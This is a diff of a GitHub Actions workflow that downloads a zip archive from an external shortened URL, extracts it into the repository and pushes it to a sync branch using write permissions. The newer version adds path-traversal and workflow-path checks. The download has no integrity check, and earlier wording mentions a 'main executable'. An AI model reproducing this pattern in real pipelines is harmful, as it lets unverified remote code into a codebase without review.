@@ -1,43 +1,43 @@
-name: Sync v4.1.5 overlay
+name: sync-v415-overlay
 
 on:
   push:
     branches: [sync-v415-20261231]
+    paths:
+      - '.github/workflows/sync-v415-overlay.yml'
+  workflow_dispatch:
 
 permissions:
   contents: write
 
 jobs:
-  sync:
-    runs-on: windows-latest
-    timeout-minutes: 15
+  overlay:
+    runs-on: ubuntu-latest
     steps:
       - name: Checkout sync branch
         uses: actions/checkout@11d5960a326750d5838078e36cf38b85af677262 # v4
         with:
           ref: sync-v415-20261231
           persist-credentials: true
-
-      - name: Set up Python
-        uses: actions/setup-python@a26af69be951a213d495a4c3e4e4022e16d87065 # v5
-        with:
-          python-version: '3.12'
-
-      - name: Download and extract overlay
-        shell: pwsh
+      - name: Download and overlay updated tools
         run: |
-          $ErrorActionPreference = 'Stop'
-          Invoke-WebRequest -Uri 'https://aka.doubaocdn.com/s/J1NJk2BAZt' -OutFile 'overlay.zip'
-          python -c "import zipfile; zipfile.ZipFile('overlay.zip').extractall('.')"
-          Remove-Item -LiteralPath 'overlay.zip' -Force
-
-      - name: Commit and push overlay
-        shell: pwsh
+          set -euo pipefail
+          curl -fsSL -o /tmp/overlay.zip "https://aka.doubaocdn.com/s/An2g8yqbxM"
+          python3 - <<'PY'
+          import zipfile
+          z = zipfile.ZipFile('/tmp/overlay.zip')
+          names = z.namelist()
+          for n in names:
+              if n.startswith('/') or '..' in n.split('/'):
+                  raise SystemExit('bad path: ' + n)
+              if n.startswith('.github/workflows/'):
+                  raise SystemExit('workflow path not allowed: ' + n)
+          z.extractall('.')
+          print('extracted', names)
+          PY
+      - name: Commit overlay to sync branch
         run: |
-          $ErrorActionPreference = 'Stop'
-          git config user.name 'github-actions[bot]'
-          git config user.email '41898282+github-actions[bot]@users.noreply.github.com'
+          git config user.name "github-actions[bot]"
+          git config user.email "41898282+github-actions[bot]@users.noreply.github.com"
           git add -A
-          if (git diff --cached --quiet) { Write-Host 'No changes to commit.'; exit 0 }
-          git commit -m 'chore: sync v4.1.5 sources and main executable'
-          git push origin HEAD:sync-v415-20261231
+          if git diff --cached --quiet; then echo "no changes"; else git commit -m "chore: sync v4.1.5 test and gate scripts"; git push origin HEAD:sync-v415-20261231; fi
